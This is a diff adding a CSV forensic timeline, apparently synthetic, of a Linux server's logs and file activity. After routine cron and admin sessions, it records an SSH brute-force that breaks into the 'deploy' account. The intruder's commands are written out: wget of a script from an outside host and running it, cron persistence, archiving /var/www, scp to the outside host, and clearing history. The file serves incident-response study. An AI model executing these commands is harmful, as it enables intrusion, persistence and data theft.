@@ -1,0 +1,298 @@
+time_utc,kind,summary,evidence
+2026-12-01 09:00:00,file_...b,"[...b] /home/deploy/.bash_history (inode 524301, r/rrw-------, uid 1001, 408 B)",fs/body.txt:6
+2026-12-01 09:00:00,file_...b,"[...b] /home/alice/.bash_history (inode 524290, r/rrw-------, uid 1000, 67 B)",fs/body.txt:7
+2026-12-01 09:00:00,file_m.cb,"[m.cb] /etc/passwd (inode 1310722, r/rrw-r--r--, uid 0, 1622 B)",fs/body.txt:8
+2026-12-03 14:02:00,file_m.cb,"[m.cb] /var/www/html/index.php (inode 131201, r/rrw-r--r--, uid 33, 4211 B)",fs/body.txt:1
+2026-12-03 14:02:00,file_m.cb,"[m.cb] /var/www/html/config.php (inode 131202, r/rrw-r-----, uid 33, 902 B)",fs/body.txt:2
+2026-12-07 00:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:1
+2026-12-07 00:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:1
+2026-12-07 00:00:02,session_closed,CRON session closed for root,var/log/auth.log:2
+2026-12-07 01:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:3
+2026-12-07 01:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:2
+2026-12-07 01:00:02,session_closed,CRON session closed for root,var/log/auth.log:4
+2026-12-07 02:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:5
+2026-12-07 02:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:3
+2026-12-07 02:00:02,session_closed,CRON session closed for root,var/log/auth.log:6
+2026-12-07 03:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:7
+2026-12-07 03:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:4
+2026-12-07 03:00:02,session_closed,CRON session closed for root,var/log/auth.log:8
+2026-12-07 04:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:9
+2026-12-07 04:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:5
+2026-12-07 04:00:02,session_closed,CRON session closed for root,var/log/auth.log:10
+2026-12-07 05:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:11
+2026-12-07 05:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:6
+2026-12-07 05:00:02,session_closed,CRON session closed for root,var/log/auth.log:12
+2026-12-07 06:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:13
+2026-12-07 06:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:7
+2026-12-07 06:00:02,session_closed,CRON session closed for root,var/log/auth.log:14
+2026-12-07 06:31:12,ssh_ok,SSH login OK (publickey) for alice from 10.0.0.5,var/log/auth.log:15
+2026-12-07 06:31:13,session_opened,sshd session opened for alice(uid=1000),var/log/auth.log:16
+2026-12-07 06:33:12,sudo,sudo by alice as root: /usr/bin/apt-get update,var/log/auth.log:17
+2026-12-07 06:45:12,session_closed,sshd session closed for alice,var/log/auth.log:18
+2026-12-07 07:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:19
+2026-12-07 07:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:8
+2026-12-07 07:00:02,session_closed,CRON session closed for root,var/log/auth.log:20
+2026-12-07 08:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:21
+2026-12-07 08:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:9
+2026-12-07 08:00:02,session_closed,CRON session closed for root,var/log/auth.log:22
+2026-12-07 09:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:23
+2026-12-07 09:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:10
+2026-12-07 09:00:02,session_closed,CRON session closed for root,var/log/auth.log:24
+2026-12-07 10:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:25
+2026-12-07 10:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:11
+2026-12-07 10:00:02,session_closed,CRON session closed for root,var/log/auth.log:26
+2026-12-07 11:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:27
+2026-12-07 11:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:12
+2026-12-07 11:00:02,session_closed,CRON session closed for root,var/log/auth.log:28
+2026-12-07 12:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:29
+2026-12-07 12:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:13
+2026-12-07 12:00:02,session_closed,CRON session closed for root,var/log/auth.log:30
+2026-12-07 13:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:31
+2026-12-07 13:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:14
+2026-12-07 13:00:02,session_closed,CRON session closed for root,var/log/auth.log:32
+2026-12-07 14:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:33
+2026-12-07 14:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:15
+2026-12-07 14:00:02,session_closed,CRON session closed for root,var/log/auth.log:34
+2026-12-07 15:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:35
+2026-12-07 15:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:16
+2026-12-07 15:00:02,session_closed,CRON session closed for root,var/log/auth.log:36
+2026-12-07 16:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:37
+2026-12-07 16:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:17
+2026-12-07 16:00:02,session_closed,CRON session closed for root,var/log/auth.log:38
+2026-12-07 17:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:39
+2026-12-07 17:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:18
+2026-12-07 17:00:02,session_closed,CRON session closed for root,var/log/auth.log:40
+2026-12-07 18:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:41
+2026-12-07 18:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:19
+2026-12-07 18:00:02,session_closed,CRON session closed for root,var/log/auth.log:42
+2026-12-07 19:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:43
+2026-12-07 19:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:20
+2026-12-07 19:00:02,session_closed,CRON session closed for root,var/log/auth.log:44
+2026-12-07 20:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:45
+2026-12-07 20:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:21
+2026-12-07 20:00:02,session_closed,CRON session closed for root,var/log/auth.log:46
+2026-12-07 21:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:47
+2026-12-07 21:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:22
+2026-12-07 21:00:02,session_closed,CRON session closed for root,var/log/auth.log:48
+2026-12-07 22:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:49
+2026-12-07 22:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:23
+2026-12-07 22:00:02,session_closed,CRON session closed for root,var/log/auth.log:50
+2026-12-07 23:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:51
+2026-12-07 23:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:24
+2026-12-07 23:00:02,session_closed,CRON session closed for root,var/log/auth.log:52
+2026-12-08 00:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:53
+2026-12-08 00:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:25
+2026-12-08 00:00:02,session_closed,CRON session closed for root,var/log/auth.log:54
+2026-12-08 01:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:55
+2026-12-08 01:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:26
+2026-12-08 01:00:02,session_closed,CRON session closed for root,var/log/auth.log:56
+2026-12-08 02:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:57
+2026-12-08 02:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:27
+2026-12-08 02:00:02,session_closed,CRON session closed for root,var/log/auth.log:58
+2026-12-08 03:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:59
+2026-12-08 03:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:28
+2026-12-08 03:00:02,session_closed,CRON session closed for root,var/log/auth.log:60
+2026-12-08 04:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:61
+2026-12-08 04:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:29
+2026-12-08 04:00:02,session_closed,CRON session closed for root,var/log/auth.log:62
+2026-12-08 05:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:63
+2026-12-08 05:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:30
+2026-12-08 05:00:02,session_closed,CRON session closed for root,var/log/auth.log:64
+2026-12-08 06:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:65
+2026-12-08 06:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:31
+2026-12-08 06:00:02,session_closed,CRON session closed for root,var/log/auth.log:66
+2026-12-08 06:28:12,ssh_ok,SSH login OK (publickey) for alice from 10.0.0.5,var/log/auth.log:67
+2026-12-08 06:28:13,session_opened,sshd session opened for alice(uid=1000),var/log/auth.log:68
+2026-12-08 06:28:13,login,login alice on pts/0 from 10.0.0.5,var/log/wtmp:1
+2026-12-08 06:28:14,file_.a..,"[.a..] /home/alice/.bash_history (inode 524290, r/rrw-------, uid 1000, 67 B)",fs/body.txt:7
+2026-12-08 06:30:12,sudo,sudo by alice as root: /usr/bin/apt-get update,var/log/auth.log:69
+2026-12-08 06:30:40,cmd,alice$ sudo apt-get update,home/alice/.bash_history:2
+2026-12-08 06:40:02,cmd,alice$ df -h,home/alice/.bash_history:4
+2026-12-08 06:41:10,cmd,alice$ exit,home/alice/.bash_history:6
+2026-12-08 06:42:12,file_m.c.,"[m.c.] /home/alice/.bash_history (inode 524290, r/rrw-------, uid 1000, 67 B)",fs/body.txt:7
+2026-12-08 06:42:12,session_closed,sshd session closed for alice,var/log/auth.log:70
+2026-12-08 06:42:12,logout,logout on pts/0,var/log/wtmp:2
+2026-12-08 07:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:71
+2026-12-08 07:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:32
+2026-12-08 07:00:02,session_closed,CRON session closed for root,var/log/auth.log:72
+2026-12-08 08:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:73
+2026-12-08 08:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:33
+2026-12-08 08:00:02,session_closed,CRON session closed for root,var/log/auth.log:74
+2026-12-08 09:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:75
+2026-12-08 09:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:34
+2026-12-08 09:00:02,session_closed,CRON session closed for root,var/log/auth.log:76
+2026-12-08 10:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:77
+2026-12-08 10:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:35
+2026-12-08 10:00:02,session_closed,CRON session closed for root,var/log/auth.log:78
+2026-12-08 11:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:79
+2026-12-08 11:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:36
+2026-12-08 11:00:02,session_closed,CRON session closed for root,var/log/auth.log:80
+2026-12-08 12:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:81
+2026-12-08 12:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:37
+2026-12-08 12:00:02,session_closed,CRON session closed for root,var/log/auth.log:82
+2026-12-08 13:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:83
+2026-12-08 13:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:38
+2026-12-08 13:00:02,session_closed,CRON session closed for root,var/log/auth.log:84
+2026-12-08 14:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:85
+2026-12-08 14:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:39
+2026-12-08 14:00:02,session_closed,CRON session closed for root,var/log/auth.log:86
+2026-12-08 15:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:87
+2026-12-08 15:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:40
+2026-12-08 15:00:02,session_closed,CRON session closed for root,var/log/auth.log:88
+2026-12-08 16:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:89
+2026-12-08 16:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:41
+2026-12-08 16:00:02,session_closed,CRON session closed for root,var/log/auth.log:90
+2026-12-08 17:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:91
+2026-12-08 17:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:42
+2026-12-08 17:00:02,session_closed,CRON session closed for root,var/log/auth.log:92
+2026-12-08 18:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:93
+2026-12-08 18:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:43
+2026-12-08 18:00:02,session_closed,CRON session closed for root,var/log/auth.log:94
+2026-12-08 19:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:95
+2026-12-08 19:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:44
+2026-12-08 19:00:02,session_closed,CRON session closed for root,var/log/auth.log:96
+2026-12-08 20:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:97
+2026-12-08 20:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:45
+2026-12-08 20:00:02,session_closed,CRON session closed for root,var/log/auth.log:98
+2026-12-08 21:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:99
+2026-12-08 21:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:46
+2026-12-08 21:00:02,session_closed,CRON session closed for root,var/log/auth.log:100
+2026-12-08 21:02:05,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:101
+2026-12-08 21:02:12,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:102
+2026-12-08 21:02:14,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:103
+2026-12-08 21:02:27,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:104
+2026-12-08 21:02:33,ssh_invalid,SSH attempt for unknown user test from 203.0.113.45,var/log/auth.log:105
+2026-12-08 21:02:35,ssh_fail,SSH failed password for test from 203.0.113.45,var/log/auth.log:106
+2026-12-08 21:02:41,ssh_invalid,SSH attempt for unknown user ubuntu from 203.0.113.45,var/log/auth.log:107
+2026-12-08 21:02:43,ssh_fail,SSH failed password for ubuntu from 203.0.113.45,var/log/auth.log:108
+2026-12-08 21:02:55,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:109
+2026-12-08 21:03:07,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:110
+2026-12-08 21:03:13,ssh_invalid,SSH attempt for unknown user oracle from 203.0.113.45,var/log/auth.log:111
+2026-12-08 21:03:15,ssh_fail,SSH failed password for oracle from 203.0.113.45,var/log/auth.log:112
+2026-12-08 21:03:26,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:113
+2026-12-08 21:03:32,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:114
+2026-12-08 21:03:34,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:115
+2026-12-08 21:03:42,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:116
+2026-12-08 21:03:51,ssh_invalid,SSH attempt for unknown user test from 203.0.113.45,var/log/auth.log:117
+2026-12-08 21:03:53,ssh_fail,SSH failed password for test from 203.0.113.45,var/log/auth.log:118
+2026-12-08 21:04:03,ssh_invalid,SSH attempt for unknown user ubuntu from 203.0.113.45,var/log/auth.log:119
+2026-12-08 21:04:05,ssh_fail,SSH failed password for ubuntu from 203.0.113.45,var/log/auth.log:120
+2026-12-08 21:04:14,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:121
+2026-12-08 21:04:22,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:122
+2026-12-08 21:04:32,ssh_invalid,SSH attempt for unknown user oracle from 203.0.113.45,var/log/auth.log:123
+2026-12-08 21:04:34,ssh_fail,SSH failed password for oracle from 203.0.113.45,var/log/auth.log:124
+2026-12-08 21:04:42,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:125
+2026-12-08 21:04:48,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:126
+2026-12-08 21:04:50,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:127
+2026-12-08 21:04:59,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:128
+2026-12-08 21:05:08,ssh_invalid,SSH attempt for unknown user test from 203.0.113.45,var/log/auth.log:129
+2026-12-08 21:05:10,ssh_fail,SSH failed password for test from 203.0.113.45,var/log/auth.log:130
+2026-12-08 21:05:20,ssh_invalid,SSH attempt for unknown user ubuntu from 203.0.113.45,var/log/auth.log:131
+2026-12-08 21:05:22,ssh_fail,SSH failed password for ubuntu from 203.0.113.45,var/log/auth.log:132
+2026-12-08 21:05:34,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:133
+2026-12-08 21:05:46,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:134
+2026-12-08 21:05:52,ssh_invalid,SSH attempt for unknown user oracle from 203.0.113.45,var/log/auth.log:135
+2026-12-08 21:05:54,ssh_fail,SSH failed password for oracle from 203.0.113.45,var/log/auth.log:136
+2026-12-08 21:06:06,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:137
+2026-12-08 21:06:14,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:138
+2026-12-08 21:06:16,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:139
+2026-12-08 21:06:28,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:140
+2026-12-08 21:06:38,ssh_invalid,SSH attempt for unknown user test from 203.0.113.45,var/log/auth.log:141
+2026-12-08 21:06:40,ssh_fail,SSH failed password for test from 203.0.113.45,var/log/auth.log:142
+2026-12-08 21:06:50,ssh_invalid,SSH attempt for unknown user ubuntu from 203.0.113.45,var/log/auth.log:143
+2026-12-08 21:06:52,ssh_fail,SSH failed password for ubuntu from 203.0.113.45,var/log/auth.log:144
+2026-12-08 21:07:03,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:145
+2026-12-08 21:07:14,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:146
+2026-12-08 21:07:23,ssh_invalid,SSH attempt for unknown user oracle from 203.0.113.45,var/log/auth.log:147
+2026-12-08 21:07:25,ssh_fail,SSH failed password for oracle from 203.0.113.45,var/log/auth.log:148
+2026-12-08 21:07:36,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:149
+2026-12-08 21:07:44,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:150
+2026-12-08 21:07:46,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:151
+2026-12-08 21:07:55,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:152
+2026-12-08 21:08:01,ssh_invalid,SSH attempt for unknown user test from 203.0.113.45,var/log/auth.log:153
+2026-12-08 21:08:03,ssh_fail,SSH failed password for test from 203.0.113.45,var/log/auth.log:154
+2026-12-08 21:08:11,ssh_invalid,SSH attempt for unknown user ubuntu from 203.0.113.45,var/log/auth.log:155
+2026-12-08 21:08:13,ssh_fail,SSH failed password for ubuntu from 203.0.113.45,var/log/auth.log:156
+2026-12-08 21:08:24,ssh_fail,SSH failed password for deploy from 203.0.113.45,var/log/auth.log:157
+2026-12-08 21:08:37,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:158
+2026-12-08 21:08:45,ssh_invalid,SSH attempt for unknown user oracle from 203.0.113.45,var/log/auth.log:159
+2026-12-08 21:08:47,ssh_fail,SSH failed password for oracle from 203.0.113.45,var/log/auth.log:160
+2026-12-08 21:08:55,ssh_fail,SSH failed password for root from 203.0.113.45,var/log/auth.log:161
+2026-12-08 21:09:05,ssh_invalid,SSH attempt for unknown user admin from 203.0.113.45,var/log/auth.log:162
+2026-12-08 21:09:07,ssh_fail,SSH failed password for admin from 203.0.113.45,var/log/auth.log:163
+2026-12-08 21:09:52,ssh_ok,SSH login OK (password) for deploy from 203.0.113.45,var/log/auth.log:164
+2026-12-08 21:09:53,session_opened,sshd session opened for deploy(uid=1001),var/log/auth.log:165
+2026-12-08 21:09:53,login,login deploy on pts/1 from 203.0.113.45,var/log/wtmp:3
+2026-12-08 21:10:00,file_.a..,"[.a..] /home/deploy/.bash_history (inode 524301, r/rrw-------, uid 1001, 408 B)",fs/body.txt:6
+2026-12-08 21:10:30,file_.a..,"[.a..] /etc/passwd (inode 1310722, r/rrw-r--r--, uid 0, 1622 B)",fs/body.txt:8
+2026-12-08 21:10:30,cmd,deploy$ id,home/deploy/.bash_history:2
+2026-12-08 21:10:41,cmd,deploy$ uname -a,home/deploy/.bash_history:4
+2026-12-08 21:11:05,cmd,deploy$ sudo -l,home/deploy/.bash_history:6
+2026-12-08 21:12:10,cmd,deploy$ wget -q http://198.51.100.7/x.sh -O /tmp/.x,home/deploy/.bash_history:8
+2026-12-08 21:12:11,file_m..b,"[m..b] /tmp/.x (inode 262150, r/rrwxr-xr-x, uid 1001, 18432 B)",fs/body.txt:3
+2026-12-08 21:12:20,file_..c.,"[..c.] /tmp/.x (inode 262150, r/rrwxr-xr-x, uid 1001, 18432 B)",fs/body.txt:3
+2026-12-08 21:12:20,cmd,deploy$ chmod +x /tmp/.x,home/deploy/.bash_history:10
+2026-12-08 21:12:25,file_.a..,"[.a..] /tmp/.x (inode 262150, r/rrwxr-xr-x, uid 1001, 18432 B)",fs/body.txt:3
+2026-12-08 21:12:25,cmd,deploy$ /tmp/.x,home/deploy/.bash_history:12
+2026-12-08 21:14:00,file_m.cb,"[m.cb] /var/spool/cron/crontabs/deploy (inode 393221, r/rrw-------, uid 1001, 41 B)",fs/body.txt:4
+2026-12-08 21:14:00,cmd,deploy$ (crontab -l 2>/dev/null; echo '*/5 * * * * /tmp/.x >/dev/null 2>&1') | crontab -,home/deploy/.bash_history:14
+2026-12-08 21:15:01,file_.a..,"[.a..] /var/spool/cron/crontabs/deploy (inode 393221, r/rrw-------, uid 1001, 41 B)",fs/body.txt:4
+2026-12-08 21:15:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:47
+2026-12-08 21:19:58,cmd,deploy$ sudo tar czf /tmp/.w.tgz /var/www,home/deploy/.bash_history:16
+2026-12-08 21:20:00,file_...b,"[...b] /tmp/.w.tgz (deleted) (inode 262151, r/rrw-r--r--, uid 0, 0 B)",fs/body.txt:5
+2026-12-08 21:20:00,sudo,sudo by deploy as root: /usr/bin/tar czf /tmp/.w.tgz /var/www,var/log/auth.log:166
+2026-12-08 21:20:01,file_.a..,"[.a..] /var/www/html/index.php (inode 131201, r/rrw-r--r--, uid 33, 4211 B)",fs/body.txt:1
+2026-12-08 21:20:01,file_.a..,"[.a..] /var/www/html/config.php (inode 131202, r/rrw-r-----, uid 33, 902 B)",fs/body.txt:2
+2026-12-08 21:20:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:48
+2026-12-08 21:20:06,file_m...,"[m...] /tmp/.w.tgz (deleted) (inode 262151, r/rrw-r--r--, uid 0, 0 B)",fs/body.txt:5
+2026-12-08 21:23:40,cmd,deploy$ scp /tmp/.w.tgz backup@198.51.100.7:/drop/,home/deploy/.bash_history:18
+2026-12-08 21:23:41,file_.a..,"[.a..] /tmp/.w.tgz (deleted) (inode 262151, r/rrw-r--r--, uid 0, 0 B)",fs/body.txt:5
+2026-12-08 21:25:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:49
+2026-12-08 21:26:02,file_..c.,"[..c.] /tmp/.w.tgz (deleted) (inode 262151, r/rrw-r--r--, uid 0, 0 B)",fs/body.txt:5
+2026-12-08 21:26:02,cmd,deploy$ rm -f /tmp/.w.tgz,home/deploy/.bash_history:20
+2026-12-08 21:26:30,file_m.c.,"[m.c.] /home/deploy/.bash_history (inode 524301, r/rrw-------, uid 1001, 408 B)",fs/body.txt:6
+2026-12-08 21:26:30,cmd,deploy$ history -c,home/deploy/.bash_history:22
+2026-12-08 21:27:04,session_closed,sshd session closed for deploy,var/log/auth.log:167
+2026-12-08 21:27:04,logout,logout on pts/1,var/log/wtmp:4
+2026-12-08 21:30:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:50
+2026-12-08 21:35:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:51
+2026-12-08 21:40:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:52
+2026-12-08 21:45:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:53
+2026-12-08 21:50:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:54
+2026-12-08 21:55:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:55
+2026-12-08 22:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:168
+2026-12-08 22:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:56
+2026-12-08 22:00:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:57
+2026-12-08 22:00:02,session_closed,CRON session closed for root,var/log/auth.log:169
+2026-12-08 22:05:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:58
+2026-12-08 22:10:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:59
+2026-12-08 22:15:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:60
+2026-12-08 22:20:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:61
+2026-12-08 22:25:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:62
+2026-12-08 22:30:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:63
+2026-12-08 22:35:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:64
+2026-12-08 22:40:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:65
+2026-12-08 22:45:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:66
+2026-12-08 22:50:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:67
+2026-12-08 22:55:01,cron_run,cron ran for deploy: /tmp/.x >/dev/null 2>&1,var/log/syslog:68
+2026-12-08 23:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:170
+2026-12-08 23:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:69
+2026-12-08 23:00:02,session_closed,CRON session closed for root,var/log/auth.log:171
+2026-12-09 00:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:172
+2026-12-09 00:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:70
+2026-12-09 00:00:02,session_closed,CRON session closed for root,var/log/auth.log:173
+2026-12-09 01:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:174
+2026-12-09 01:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:71
+2026-12-09 01:00:02,session_closed,CRON session closed for root,var/log/auth.log:175
+2026-12-09 02:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:176
+2026-12-09 02:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:72
+2026-12-09 02:00:02,session_closed,CRON session closed for root,var/log/auth.log:177
+2026-12-09 03:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:178
+2026-12-09 03:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:73
+2026-12-09 03:00:02,session_closed,CRON session closed for root,var/log/auth.log:179
+2026-12-09 04:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:180
